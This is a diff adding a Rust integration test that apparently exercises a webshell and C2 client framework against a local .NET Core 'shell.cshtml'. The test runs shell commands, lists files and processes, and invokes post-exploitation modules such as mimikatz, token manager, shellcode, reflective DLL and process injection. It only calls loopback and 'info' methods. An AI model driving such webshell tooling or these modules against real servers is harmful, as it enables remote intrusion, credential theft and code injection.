@@ -823,3 +823,128 @@ async fn dotnet_csharp_fix_verify_live() {
         "builtin SqlClient provider should be found: {ms}"
     );
 }
+
+#[tokio::test]
+#[ignore = "requires local .NET Core Kestrel host serving generated .cshtml on 127.0.0.1:18670"]
+async fn netcore_cshtml_live_loopback() {
+    let url = std::env::var("WSNET_NETCORE_URL")
+        .unwrap_or_else(|_| "http://127.0.0.1:18670/shell.cshtml".into());
+    let mut profile = profile(&url, RuntimeKind::NetCore);
+    let yaml = match std::env::var("WSNET_PROFILE") {
+        Ok(path) => std::fs::read_to_string(&path).expect("read profile yaml"),
+        Err(_) => PROFILE_YAML.to_string(),
+    };
+    let c2 = Arc::new(C2Profile::parse("live-netcore", &yaml).unwrap());
+    let codec: Arc<dyn TrafficCodec> = Arc::new(ProfileCodec::new(c2.clone()));
+    let cfg = HttpClientConfig::from_profile(&profile);
+    let headers = profile.default_request_headers();
+    let channel = Arc::new(
+        ProfileChannel::new_with_bind_key(
+            c2,
+            profile.url.clone(),
+            cfg,
+            headers,
+            &profile.auth.password,
+        )
+        .unwrap(),
+    ) as Arc<dyn RequestChannel>;
+    profile.req_left.clear();
+    profile.req_right.clear();
+    let client = ShellClient::new(profile, codec, channel);
+    let driver = DotnetWsDriver::netcore();
+
+    let info = driver
+        .execute(&client, Operation::Info)
+        .await
+        .expect("info");
+    println!("NETCORE INFO: {info:?}");
+    assert!(matches!(info, OperationResult::Basic(_)));
+
+    let cmd = driver
+        .execute(
+            &client,
+            Operation::Cmd {
+                command: "echo netcore-live-ok".into(),
+            },
+        )
+        .await
+        .expect("cmd");
+    println!("NETCORE CMD: {cmd:?}");
+    match cmd {
+        OperationResult::Cmd { stdout, exit_code } => {
+            assert!(stdout.contains("netcore-live-ok"), "stdout={stdout:?}");
+            assert_eq!(exit_code, 0);
+        }
+        other => panic!("unexpected cmd: {other:?}"),
+    }
+
+    let list = driver
+        .execute(&client, Operation::FileList { path: ".".into() })
+        .await
+        .expect("list");
+    match &list {
+        OperationResult::Files(entries) => {
+            println!("NETCORE FILES: {} entries", entries.len());
+            assert!(!entries.is_empty());
+        }
+        other => panic!("unexpected list: {other:?}"),
+    }
+
+    let procs = driver
+        .execute(
+            &client,
+            Operation::ModuleInvoke {
+                module: "taskmanager".into(),
+                params_json: json!({"method": "list", "args": {}}).to_string(),
+            },
+        )
+        .await
+        .expect("module");
+    match procs {
+        OperationResult::Json { json } => {
+            let v: Value = serde_json::from_str(&json).unwrap();
+            assert!(
+                v.get("processes")
+                    .and_then(|p| p.as_array())
+                    .map(|a| !a.is_empty())
+                    .unwrap_or(false),
+                "v={v}"
+            );
+        }
+        other => panic!("unexpected module result: {other:?}"),
+    }
+
+    // Extended .NET Core post-ex modules (relay_common + module on demand).
+    for (module, method, needle) in [
+        ("policyprobe", "info", "policyprobe"),
+        ("mimikatz", "info", "mimikatz"),
+        ("presets", "info", "presets"),
+        ("tokenmanager", "list", "success"),
+        ("bof", "info", "bof"),
+        ("shellcode", "info", "shellcode"),
+        ("reflective_dll", "info", "reflective"),
+        ("process_inject", "info", "process"),
+        ("sharpweb", "info", "sharpweb"),
+    ] {
+        let res = driver
+            .execute(
+                &client,
+                Operation::ModuleInvoke {
+                    module: module.into(),
+                    params_json: json!({"method": method, "args": {}}).to_string(),
+                },
+            )
+            .await
+            .unwrap_or_else(|e| panic!("{module}.{method}: {e}"));
+        match res {
+            OperationResult::Json { json } => {
+                println!("NETCORE MODULE {module}: {}", &json[..json.len().min(180)]);
+                assert!(
+                    json.to_ascii_lowercase().contains(needle),
+                    "{module} unexpected result: {json}"
+                );
+            }
+            other => panic!("{module}: unexpected result: {other:?}"),
+        }
+    }
+}
